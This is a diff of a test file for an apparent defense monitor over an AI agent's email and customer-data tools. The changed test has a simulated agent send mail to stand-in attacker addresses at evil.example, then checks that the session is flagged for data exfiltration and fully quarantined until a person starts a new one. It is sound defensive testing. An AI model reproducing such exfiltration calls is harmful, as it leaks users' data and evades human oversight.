@@ -87,10 +87,10 @@ test('defense: a poisoned message is an incident even when the agent never acted
   const z = opsWorld(); try { const a = z.mk('reader'); await a.call('read_email', { id: 1 }); assert.deepEqual((await defense(z.as('defense').c)).summary.incidents, [], 'an ordinary email is not an incident'); } finally { z.close(); }
 });
 
-test('defense: exfiltration attempts quarantine the session: state changes stop, reads wait for a human', async () => {
+test('defense: exfiltration attempts quarantine the session: state changes stop, and reads as well: only a person can go on, in a new session', async () => {
   const w = opsWorld(); try {
     const a = w.mk('leaky'); for (const d of ['x@evil.example', 'y@evil.example']) await a.call('send_email', { to: d, subject: 's', body: 'b' }); const r = await defense(w.as('defense').c); assert.equal((r.summary.incidents as any[])[0].rule, 'DATA_EXFILTRATION_ATTEMPTS');
-    assert.equal((await a.call('get_customer', { id: 1 })).status, 'PENDING_APPROVAL'); const b = await a.call('bulk_update', { ids: [1] }); assert.equal(b.status, 'DENIED'); assert.ok(b.findings.some((f) => f.code === 'INJECTION_SUSPECTED'));
+    for (const b of [await a.call('get_customer', { id: 1 }), await a.call('bulk_update', { ids: [1] })]) { assert.equal(b.status, 'DENIED'); assert.equal(b.findings[0].code, 'SESSION_QUARANTINED'); }
   } finally { w.close(); }
 });
 
